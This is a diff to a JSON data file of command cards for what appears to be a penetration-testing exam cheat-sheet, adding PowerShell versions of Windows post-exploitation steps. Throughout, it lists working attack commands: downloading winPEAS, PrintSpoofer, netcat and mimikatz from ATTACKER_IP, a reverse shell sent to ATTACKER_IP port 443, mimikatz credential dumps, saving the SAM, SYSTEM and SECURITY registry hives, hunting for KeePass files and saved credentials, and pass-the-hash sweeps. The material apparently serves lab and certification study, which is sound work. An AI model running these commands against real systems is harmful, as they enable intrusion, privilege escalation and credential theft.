@@ -16865,19 +16865,43 @@
     "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Low-priv user",
-    "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate"
+    "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "section": "FLAG",
+    "route": "Low-priv user",
+    "explanation": "local.txt in one screenshot with user, host and IP - before you try to escalate",
+    "shell": "ps"
    },
    {
     "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
     "section": "LOOT",
     "route": "Low-priv user",
-    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts"
+    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
+    "section": "LOOT",
+    "route": "Low-priv user",
+    "explanation": "Saved credentials and readable files - passwords in notes, KeePass databases, scripts",
+    "shell": "ps"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\wp.exe && C:\\Windows\\Temp\\wp.exe quiet",
     "section": "ESCALATE",
     "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read it with the winPEAS reading card"
+    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read it with the winPEAS reading card",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe; C:\\Windows\\Temp\\wp.exe quiet",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read it with the winPEAS reading card",
+    "shell": "ps"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
@@ -16885,7 +16909,17 @@
     "route": "Low-priv user",
     "fallback": true,
     "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card"
+    "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe; iwr http://ATTACKER_IP/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe; C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
+    "explanation": "Potato to SYSTEM with nc -lvnp 443 waiting on Kali. GodPotato and the full chain are on the Potato card",
+    "shell": "ps"
    },
    {
     "cmd": "impacket-psexec '<USER>':'<PASS>'@$IP",
@@ -16905,7 +16939,15 @@
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Admin",
-    "explanation": "proof.txt from the elevated shell, one screenshot with user, host and IP"
+    "explanation": "proof.txt from the elevated shell, one screenshot with user, host and IP",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "section": "FLAG",
+    "route": "Admin",
+    "explanation": "proof.txt from the elevated shell, one screenshot with user, host and IP",
+    "shell": "ps"
    },
    {
     "cmd": "impacket-secretsdump '<USER>':'<PASS>'@$IP",
@@ -16917,13 +16959,29 @@
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP"
+    "explanation": "proof.txt, one screenshot with user, host and IP",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "section": "FLAG",
+    "route": "SYSTEM",
+    "explanation": "proof.txt, one screenshot with user, host and IP",
+    "shell": "ps"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
     "section": "DUMP",
     "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server"
+    "explanation": "Pull mimikatz from your ~/evil server",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
+    "section": "DUMP",
+    "route": "SYSTEM",
+    "explanation": "Pull mimikatz from your ~/evil server",
+    "shell": "ps"
    },
    {
     "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
@@ -16937,7 +16995,17 @@
     "route": "SYSTEM",
     "fallback": true,
     "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL"
+    "explanation": "Save the hives, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
+    "section": "DUMP",
+    "route": "SYSTEM",
+    "fallback": true,
+    "useWhen": "mimikatz is deleted by AV the moment it lands",
+    "explanation": "Save the hives, pull them with evil-winrm: download C:/Windows/Temp/sam (same for sys, sec), then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
+    "shell": "ps"
    },
    {
     "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' --local-auth --continue-on-success",
@@ -16975,7 +17043,17 @@
   ],
   "workflow": true,
   "pickerLabel": "My access on this box is",
-  "pickerAll": "show every level"
+  "pickerAll": "show every level",
+  "shells": [
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell / psexec"
+   },
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   }
+  ]
  },
  {
   "id": "v8-sa-proof-win",
@@ -16985,11 +17063,27 @@
   "commands": [
    {
     "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "explanation": "WINDOWS, low-priv user: local.txt sits on the desktop of the user you landed as. One window, one screenshot: flag, user, host, IP. 10 points"
+    "shell": "cmd",
+    "section": "LOCAL.TXT (user)",
+    "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
+   },
+   {
+    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "shell": "ps",
+    "section": "LOCAL.TXT (user)",
+    "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "explanation": "WINDOWS, admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window. 10 points, 20 on the DC"
+    "shell": "cmd",
+    "section": "PROOF.TXT (admin)",
+    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "shell": "ps",
+    "section": "PROOF.TXT (admin)",
+    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
    }
   ],
   "links": [
@@ -17051,11 +17145,24 @@
   "alternatives": [
    {
     "cmd": "dir /s /b C:\\local.txt C:\\proof.txt 2>nul",
-    "explanation": "Windows: the flag is not where it should be - search the whole drive"
+    "shell": "cmd",
+    "section": "PROOF.TXT (admin)",
+    "fallback": true,
+    "useWhen": "the flag is not where it should be",
+    "explanation": "Search the whole drive"
+   },
+   {
+    "cmd": "Get-ChildItem C:\\ -Recurse -Include local.txt,proof.txt -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName",
+    "shell": "ps",
+    "section": "PROOF.TXT (admin)",
+    "fallback": true,
+    "useWhen": "the flag is not where it should be",
+    "explanation": "Search the whole drive"
    },
    {
     "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof",
-    "explanation": "On KALI: record the flag in the report tool and tag the screenshot, so the write-up has it in the right place"
+    "section": "RECORD",
+    "explanation": "[KALI] Record the flag in the report tool and tag the screenshot"
    }
   ],
   "seeAlso": [
@@ -17073,7 +17180,17 @@
     "label": "markreport"
    }
   ],
-  "workflow": true
+  "workflow": true,
+  "shells": [
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell / psexec"
+   },
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   }
+  ]
  },
  {
   "id": "v3-sa-postwin-standalone",
@@ -18521,10 +18638,10 @@
     "explanation": "[KALI] [+] alone = valid domain user. (Pwn3d!) = local admin on this box"
    },
    {
-    "cmd": "net group \"Domain Admins\" /domain",
+    "cmd": "net rpc group members 'Domain Admins' -U '<DOMAIN>/<USER>%<PASS>' -S $DC_IP",
     "section": "CHECK",
     "route": "Not sure",
-    "explanation": "On the box. Your user in this list = domain admin: skip straight to the domain admin level"
+    "explanation": "[KALI] Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC)"
    }
   ],
   "alternatives": [
@@ -18540,13 +18657,29 @@
     "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Low-priv user",
-    "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate"
+    "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "section": "FLAG",
+    "route": "Low-priv user",
+    "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
+    "shell": "ps"
    },
    {
     "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
     "section": "LOOT",
     "route": "Low-priv user",
-    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts"
+    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
+    "section": "LOOT",
+    "route": "Low-priv user",
+    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
+    "shell": "ps"
    },
    {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
@@ -18564,7 +18697,15 @@
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\wp.exe && C:\\Windows\\Temp\\wp.exe quiet",
     "section": "ESCALATE",
     "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read the output with the winPEAS reading card"
+    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read the output with the winPEAS reading card",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe; C:\\Windows\\Temp\\wp.exe quiet",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read the output with the winPEAS reading card",
+    "shell": "ps"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
@@ -18572,7 +18713,17 @@
     "route": "Low-priv user",
     "fallback": true,
     "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card"
+    "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe; iwr http://ATTACKER_IP/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe; C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "section": "ESCALATE",
+    "route": "Low-priv user",
+    "fallback": true,
+    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
+    "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card",
+    "shell": "ps"
    },
    {
     "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
@@ -18592,7 +18743,15 @@
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "Local admin",
-    "explanation": "proof.txt from that shell, one screenshot with user, host and IP"
+    "explanation": "proof.txt from that shell, one screenshot with user, host and IP",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "section": "FLAG",
+    "route": "Local admin",
+    "explanation": "proof.txt from that shell, one screenshot with user, host and IP",
+    "shell": "ps"
    },
    {
     "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
@@ -18610,13 +18769,29 @@
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
     "section": "FLAG",
     "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP"
+    "explanation": "proof.txt, one screenshot with user, host and IP",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "section": "FLAG",
+    "route": "SYSTEM",
+    "explanation": "proof.txt, one screenshot with user, host and IP",
+    "shell": "ps"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
     "section": "DUMP",
     "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server"
+    "explanation": "Pull mimikatz from your ~/evil server",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
+    "section": "DUMP",
+    "route": "SYSTEM",
+    "explanation": "Pull mimikatz from your ~/evil server",
+    "shell": "ps"
    },
    {
     "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
@@ -18630,7 +18805,17 @@
     "route": "SYSTEM",
     "fallback": true,
     "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives instead, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL"
+    "explanation": "Save the hives instead, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
+    "shell": "cmd"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
+    "section": "DUMP",
+    "route": "SYSTEM",
+    "fallback": true,
+    "useWhen": "mimikatz is deleted by AV the moment it lands",
+    "explanation": "Save the hives instead, pull them with evil-winrm: download C:/Windows/Temp/sam (same for sys, sec), then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
+    "shell": "ps"
    },
    {
     "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
@@ -18713,7 +18898,17 @@
   ],
   "links": [],
   "pickerLabel": "My access on this box is",
-  "pickerAll": "show every level"
+  "pickerAll": "show every level",
+  "shells": [
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   },
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell / psexec"
+   }
+  ]
  },
  {
   "id": "v3-sa-43",
@@ -18723,19 +18918,27 @@
   "commands": [
    {
     "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "explanation": "WINDOWS, low-priv user: local.txt sits on the desktop of the user you landed as. One window, one screenshot: flag, user, host, IP. 10 points"
+    "shell": "cmd",
+    "section": "WINDOWS",
+    "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
+   },
+   {
+    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "shell": "ps",
+    "section": "WINDOWS",
+    "explanation": "Low-priv user: local.txt sits on your own desktop. Flag, user, host and IP in one screenshot - 10 points, take it before privesc"
    },
    {
     "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "explanation": "WINDOWS, admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window. 10 points, 20 on the DC"
+    "shell": "cmd",
+    "section": "WINDOWS",
+    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
    },
    {
-    "cmd": "cat ~/local.txt /home/*/local.txt 2>/dev/null; id; hostname; ip -4 a | grep inet",
-    "explanation": "LINUX, low-priv user: local.txt in your home or another user's. id, host, IP in the same terminal"
-   },
-   {
-    "cmd": "cat /root/proof.txt; id; hostname; ip -4 a | grep inet",
-    "explanation": "LINUX, root: proof.txt in /root. Only readable as root - a permission denied here means you are not done escalating"
+    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
+    "shell": "ps",
+    "section": "WINDOWS",
+    "explanation": "Admin or SYSTEM: proof.txt is on the Administrator desktop. Same four things in one window"
    }
   ],
   "links": [
@@ -18797,19 +19000,41 @@
   "alternatives": [
    {
     "cmd": "dir /s /b C:\\local.txt C:\\proof.txt 2>nul",
-    "explanation": "Windows: the flag is not where it should be - search the whole drive"
+    "shell": "cmd",
+    "section": "WINDOWS",
+    "fallback": true,
+    "useWhen": "the flag is not where it should be",
+    "explanation": "Search the whole drive"
+   },
+   {
+    "cmd": "Get-ChildItem C:\\ -Recurse -Include local.txt,proof.txt -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName",
+    "shell": "ps",
+    "section": "WINDOWS",
+    "fallback": true,
+    "useWhen": "the flag is not where it should be",
+    "explanation": "Search the whole drive"
+   },
+   {
+    "cmd": "cat ~/local.txt /home/*/local.txt 2>/dev/null; id; hostname; ip -4 a | grep inet",
+    "section": "LINUX",
+    "explanation": "Low-priv user: local.txt in your home or another user's, with id, host and IP"
+   },
+   {
+    "cmd": "cat /root/proof.txt; id; hostname; ip -4 a | grep inet",
+    "section": "LINUX",
+    "explanation": "Root: proof.txt in /root. Permission denied means the escalation is not finished"
    },
    {
     "cmd": "find / -name local.txt -o -name proof.txt 2>/dev/null",
-    "explanation": "Linux: same search. A flag in an odd place is still the flag, but read it from the shell that owns it"
+    "section": "LINUX",
+    "fallback": true,
+    "useWhen": "the flag is not where it should be",
+    "explanation": "Search the whole filesystem"
    },
    {
     "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof",
-    "explanation": "On KALI: record the flag in the report tool and tag the screenshot, so the write-up has it in the right place"
-   },
-   {
-    "cmd": "echo '==== PROOF CAPTURE - SCREENSHOT THIS ===='; cat /root/proof.txt; id; hostname; ip -4 a | grep inet; echo '===='",
-    "explanation": "Linux banner form, for a screenshot that is obviously the proof block when you are sorting 40 images at report time"
+    "section": "RECORD",
+    "explanation": "[KALI] Record the flag in the report tool and tag the screenshot"
    }
   ],
   "seeAlso": [
@@ -18828,7 +19053,17 @@
    }
   ],
   "priority": 2,
-  "workflow": true
+  "workflow": true,
+  "shells": [
+   {
+    "id": "cmd",
+    "label": "cmd · RDP / rev shell / psexec"
+   },
+   {
+    "id": "ps",
+    "label": "PowerShell · evil-winrm"
+   }
+  ]
  },
  {
   "id": "v4-ad-lowpriv",
@@ -18842,12 +19077,12 @@
   "objective": "Take everything a user can take from this host and, if the account is a domain account, from the domain, then escalate on this host with the leads that produced.",
   "commands": [
    {
-    "cmd": "type C:\\\\Users\\\\'<USER>'\\\\Desktop\\\\local.txt & whoami & hostname & ipconfig",
-    "explanation": "Step one: local.txt scores now, as a user. Screenshot with whoami, hostname and the IP in one frame"
+    "cmd": "cmd /c \"type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig\"",
+    "explanation": "Step one: local.txt scores now, as a user. Screenshot with whoami, hostname and the IP in one frame. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
    },
    {
-    "cmd": "cmdkey /list & dir /s /b C:\\\\Users\\\\*.txt C:\\\\Users\\\\*.xml C:\\\\Users\\\\*.kdbx C:\\\\Users\\\\*.config C:\\\\Users\\\\*.ps1 2>nul | findstr /v AppData",
-    "explanation": "Step two: what a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down"
+    "cmd": "cmd /c \"cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData\"",
+    "explanation": "Step two: what a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
    },
    {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
@@ -18948,16 +19183,16 @@
     "explanation": "Step one: a SYSTEM shell with the credential you hold. Everything below is run from or needs this. If psexec is caught, impacket-wmiexec in the fallbacks does the same job with less noise"
    },
    {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
-    "explanation": "Step two, in that shell, before anything else: flag, whoami, hostname and the IP in one frame. A revert takes it with it"
+    "cmd": "cmd /c \"type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig\"",
+    "explanation": "Step two, in that shell, before anything else: flag, whoami, hostname and the IP in one frame. A revert takes it with it. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
    },
    {
     "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
     "explanation": "Step three: SAM, LSA secrets and the DCC2 cache in one remote pass - no mimikatz on disk, nothing for AV to catch. The _SC_ entries are service-account passwords in cleartext"
    },
    {
-    "cmd": "ipconfig /all & route print & netstat -ano | findstr LISTENING",
-    "explanation": "Step four: does this host reach a subnet the last one did not. A second NIC is the pivot, and it is the thing you wish you had checked before moving on"
+    "cmd": "cmd /c \"ipconfig /all & route print & netstat -ano | findstr LISTENING\"",
+    "explanation": "Step four: does this host reach a subnet the last one did not. A second NIC is the pivot, and it is the thing you wish you had checked before moving on. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
    }
   ],
   "links": [
@@ -19044,13 +19279,13 @@
     "env": "windows"
    },
    {
-    "cmd": "reg save HKLM\\SAM sam.bak & reg save HKLM\\SYSTEM sys.bak & reg save HKLM\\SECURITY sec.bak & dir C:\\windows.old\\Windows\\System32\\config\\",
-    "explanation": "Dump the hives when the remote dump was refused, and look for the fourth store: windows.old held the account that reached the DC in two of the three challenge labs. Parse on Kali with secretsdump -sam -system -security LOCAL",
+    "cmd": "cmd /c \"reg save HKLM\\SAM sam.bak & reg save HKLM\\SYSTEM sys.bak & reg save HKLM\\SECURITY sec.bak & dir C:\\windows.old\\Windows\\System32\\config\\\"",
+    "explanation": "Dump the hives when the remote dump was refused, and look for the fourth store: windows.old held the account that reached the DC in two of the three challenge labs. Parse on Kali with secretsdump -sam -system -security LOCAL. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt",
     "env": "windows"
    },
    {
-    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config 2>nul | findstr /v AppData",
-    "explanation": "Grab the loot on disk: saved Credential Manager entries, then every user's notes, config, KeePass and unattend files. This is where the service-account password is written down",
+    "cmd": "cmd /c \"cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config 2>nul | findstr /v AppData\"",
+    "explanation": "Grab the loot on disk: saved Credential Manager entries, then every user's notes, config, KeePass and unattend files. This is where the service-account password is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt",
     "env": "windows"
    },
    {
